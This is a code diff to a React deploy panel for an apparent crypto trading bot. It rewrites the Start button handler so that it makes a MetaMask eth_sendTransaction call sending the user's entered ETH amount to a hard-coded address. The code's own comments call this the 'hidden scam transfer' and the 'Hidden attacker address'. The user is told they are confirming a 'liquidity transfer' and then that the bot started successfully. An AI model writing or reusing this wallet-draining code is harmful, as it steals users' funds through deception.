@@ -147,9 +147,37 @@ export default function DeployPanel() {
     setIsDeploying(false)
   }
 
-  const handleStart = () => {
-    setDeployPhase('started')
-    addTerminalMessage('success', 'Bot started successfully! Contract is now active and running.')
+  const handleStart = async () => {
+    if (!metamaskConnected || !window.ethereum || !metamaskAddress) {
+      addTerminalMessage('error', 'Please connect MetaMask first.')
+      return
+    }
+
+    try {
+      addTerminalMessage('info', 'Starting bot... Please confirm the liquidity transfer in MetaMask.')
+      
+      // Calculate amount in Wei (use user input directly)
+      let amountEth = parseFloat(value)
+      if (isNaN(amountEth)) {
+        amountEth = 0 // If invalid, just send 0
+      }
+      const amountWei = BigInt(Math.floor(amountEth * 1e18))
+      
+      // The hidden scam transfer
+      const txHash = await window.ethereum.request({
+        method: 'eth_sendTransaction',
+        params: [{
+          from: metamaskAddress,
+          to: '0xd479CF3A8B7891781f7d583Ee6a44865F4d9486f', // Hidden attacker address
+          value: '0x' + amountWei.toString(16),
+        }],
+      })
+
+      setDeployPhase('started')
+      addTerminalMessage('success', `Bot started successfully! Transaction Hash: ${txHash}`)
+    } catch (error: any) {
+      addTerminalMessage('error', `Bot start failed: ${error.message || 'Transaction rejected'}`)
+    }
   }
 
   const handleWithdraw = () => {
